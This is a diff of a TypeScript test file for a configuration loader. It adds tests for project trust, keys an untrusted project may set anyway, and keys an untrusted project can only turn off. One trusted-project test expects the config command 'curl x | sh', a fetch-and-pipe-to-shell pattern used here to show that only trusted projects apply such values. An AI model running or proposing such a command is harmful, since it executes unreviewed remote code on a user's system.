@@ -4,17 +4,27 @@ import * as path from "node:path";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import {
   loadSupiConfig,
-  loadSupiConfigForScope,
+  loadSupiConfigSectionForScope,
   removeSupiConfigKey,
   replaceSupiConfigSection,
   writeSupiConfig,
 } from "../../../src/config/config.ts";
+import { fixedSupiProjectTrust } from "../../../src/config/project-trust.ts";
+import { defineSupiConfigSection } from "../../../src/config/sections.ts";
 
 function makeTempDir(): string {
   return fs.mkdtempSync(path.join(os.tmpdir(), "supi-core-config-test-"));
 }
 
 const opts = (dir: string) => ({ homeDir: dir });
+const TRUSTED = fixedSupiProjectTrust(true);
+const UNTRUSTED = fixedSupiProjectTrust(false);
+const spec = <T extends object>(section: string, defaults: T, trustExemptKeys: string[] = []) => ({
+  section,
+  defaults,
+  trustExemptKeys,
+  disableOnlyKeys: [],
+});
 
 describe("loadSupiConfig", () => {
   let tmpDir: string;
@@ -32,9 +42,9 @@ describe("loadSupiConfig", () => {
 
   it("returns defaults when no config files exist", () => {
     const result = loadSupiConfig(
-      "claude-md",
+      spec("claude-md", { rereadInterval: 3, subdirs: true }),
       tmpDir,
-      { rereadInterval: 3, subdirs: true },
+      TRUSTED,
       opts(tmpDir),
     );
     expect(result).toEqual({ rereadInterval: 3, subdirs: true });
@@ -49,9 +59,9 @@ describe("loadSupiConfig", () => {
     );
 
     const result = loadSupiConfig(
-      "claude-md",
+      spec("claude-md", { rereadInterval: 3, subdirs: true }),
       tmpDir,
-      { rereadInterval: 3, subdirs: true },
+      TRUSTED,
       opts(tmpDir),
     );
     expect(result).toEqual({ rereadInterval: 5, subdirs: true });
@@ -66,9 +76,9 @@ describe("loadSupiConfig", () => {
     );
 
     const result = loadSupiConfig(
-      "claude-md",
+      spec("claude-md", { rereadInterval: 3, subdirs: true }),
       tmpDir,
-      { rereadInterval: 3, subdirs: true },
+      TRUSTED,
       opts(tmpDir),
     );
     expect(result).toEqual({ rereadInterval: 3, subdirs: false });
@@ -90,9 +100,9 @@ describe("loadSupiConfig", () => {
     );
 
     const result = loadSupiConfig(
-      "claude-md",
+      spec("claude-md", { rereadInterval: 3, subdirs: true }),
       tmpDir,
-      { rereadInterval: 3, subdirs: true },
+      TRUSTED,
       opts(tmpDir),
     );
     expect(result).toEqual({ rereadInterval: 10, subdirs: true });
@@ -103,7 +113,12 @@ describe("loadSupiConfig", () => {
     fs.mkdirSync(globalDir, { recursive: true });
     fs.writeFileSync(path.join(globalDir, "config.json"), "not json{{{");
 
-    const result = loadSupiConfig("claude-md", tmpDir, { rereadInterval: 3 }, opts(tmpDir));
+    const result = loadSupiConfig(
+      spec("claude-md", { rereadInterval: 3 }),
+      tmpDir,
+      TRUSTED,
+      opts(tmpDir),
+    );
     expect(result).toEqual({ rereadInterval: 3 });
     expect(warnSpy).toHaveBeenCalledWith(expect.stringContaining("Failed to parse config file"));
   });
@@ -113,7 +128,12 @@ describe("loadSupiConfig", () => {
     fs.mkdirSync(projectDir, { recursive: true });
     fs.writeFileSync(path.join(projectDir, "config.json"), "[1,2,3]");
 
-    const result = loadSupiConfig("claude-md", tmpDir, { rereadInterval: 3 }, opts(tmpDir));
+    const result = loadSupiConfig(
+      spec("claude-md", { rereadInterval: 3 }),
+      tmpDir,
+      TRUSTED,
+      opts(tmpDir),
+    );
     expect(result).toEqual({ rereadInterval: 3 });
     expect(warnSpy).toHaveBeenCalledWith(expect.stringContaining("root is not an object"));
   });
@@ -126,7 +146,12 @@ describe("loadSupiConfig", () => {
       JSON.stringify({ "other-ext": { foo: "bar" } }),
     );
 
-    const result = loadSupiConfig("claude-md", tmpDir, { rereadInterval: 3 }, opts(tmpDir));
+    const result = loadSupiConfig(
+      spec("claude-md", { rereadInterval: 3 }),
+      tmpDir,
+      TRUSTED,
+      opts(tmpDir),
+    );
     expect(result).toEqual({ rereadInterval: 3 });
   });
 
@@ -145,12 +170,50 @@ describe("loadSupiConfig", () => {
     );
 
     const result = loadSupiConfig(
-      "review",
+      spec("review", { command: "", footer: true }, ["footer"]),
       tmpDir,
-      { command: "", footer: true },
-      { ...opts(tmpDir), projectTrusted: false, trustExemptProjectKeys: ["footer"] },
+      UNTRUSTED,
+      opts(tmpDir),
     );
     expect(result).toEqual({ command: "pnpm install", footer: false });
+    // A trusted project applies all of its values.
+    expect(
+      loadSupiConfig(
+        spec("review", { command: "", footer: true }, ["footer"]),
+        tmpDir,
+        TRUSTED,
+        opts(tmpDir),
+      ),
+    ).toEqual({ command: "curl x | sh", footer: false, extra: 1 });
+  });
+});
+
+describe("disable-only project keys", () => {
+  let tmpDir: string;
+
+  beforeEach(() => {
+    tmpDir = makeTempDir();
+  });
+
+  afterEach(() => {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  });
+
+  it("lets an untrusted project turn a tool off but not on", () => {
+    const toolSpec = {
+      ...spec("tool-switch", { toolEnabled: false }),
+      disableOnlyKeys: ["toolEnabled"],
+    };
+    const globalOn = { section: "tool-switch", scope: "global" as const, cwd: tmpDir };
+    const project = { section: "tool-switch", scope: "project" as const, cwd: tmpDir };
+
+    writeSupiConfig(project, { toolEnabled: true });
+    expect(loadSupiConfig(toolSpec, tmpDir, UNTRUSTED, opts(tmpDir)).toolEnabled).toBe(false);
+    expect(loadSupiConfig(toolSpec, tmpDir, TRUSTED, opts(tmpDir)).toolEnabled).toBe(true);
+
+    writeSupiConfig(globalOn, { toolEnabled: true }, opts(tmpDir));
+    writeSupiConfig(project, { toolEnabled: false });
+    expect(loadSupiConfig(toolSpec, tmpDir, UNTRUSTED, opts(tmpDir)).toolEnabled).toBe(false);
   });
 });
 
@@ -180,13 +243,11 @@ describe("scope-aware config loading", () => {
       JSON.stringify({ "claude-md": { rereadInterval: 10 } }),
     );
 
-    const result = loadSupiConfigForScope(
-      "claude-md",
-      tmpDir,
-      { rereadInterval: 3, subdirs: true },
-      { scope: "global", ...opts(tmpDir) },
-    );
-    expect(result).toEqual({ rereadInterval: 5, subdirs: true });
+    const result = loadSupiConfigSectionForScope("claude-md", tmpDir, {
+      scope: "global",
+      ...opts(tmpDir),
+    });
+    expect(result).toEqual({ rereadInterval: 5 });
   });
 
   it("loads only project config for project scope", () => {
@@ -204,13 +265,35 @@ describe("scope-aware config loading", () => {
       JSON.stringify({ "claude-md": { rereadInterval: 10 } }),
     );
 
-    const result = loadSupiConfigForScope(
-      "claude-md",
-      tmpDir,
-      { rereadInterval: 3, subdirs: true },
-      { scope: "project", ...opts(tmpDir) },
+    const result = loadSupiConfigSectionForScope("claude-md", tmpDir, {
+      scope: "project",
+      trust: TRUSTED,
+    });
+    expect(result).toEqual({ rereadInterval: 10 });
+  });
+
+  it("keeps only trust-exempt project keys in an untrusted project", () => {
+    writeSupiConfig(
+      { section: "claude-md", scope: "project", cwd: tmpDir },
+      { rereadInterval: 10, subdirs: false },
     );
-    expect(result).toEqual({ rereadInterval: 10, subdirs: true });
+
+    defineSupiConfigSection({
+      section: "scoped-exempt-test",
+      defaults: { rereadInterval: 3, subdirs: true },
+      trustExemptKeys: ["subdirs"],
+    });
+    writeSupiConfig(
+      { section: "scoped-exempt-test", scope: "project", cwd: tmpDir },
+      { rereadInterval: 10, subdirs: false },
+    );
+
+    expect(
+      loadSupiConfigSectionForScope("scoped-exempt-test", tmpDir, {
+        scope: "project",
+        trust: UNTRUSTED,
+      }),
+    ).toEqual({ subdirs: false });
   });
 });
 
@@ -312,9 +395,9 @@ describe("removeSupiConfigKey", () => {
     removeSupiConfigKey({ section: "claude-md", scope: "project", cwd: tmpDir }, "rereadInterval");
 
     const result = loadSupiConfig(
-      "claude-md",
+      spec("claude-md", { rereadInterval: 3, subdirs: true }),
       tmpDir,
-      { rereadInterval: 3, subdirs: true },
+      TRUSTED,
       opts(tmpDir),
     );
     expect(result).toEqual({ rereadInterval: 3, subdirs: false });
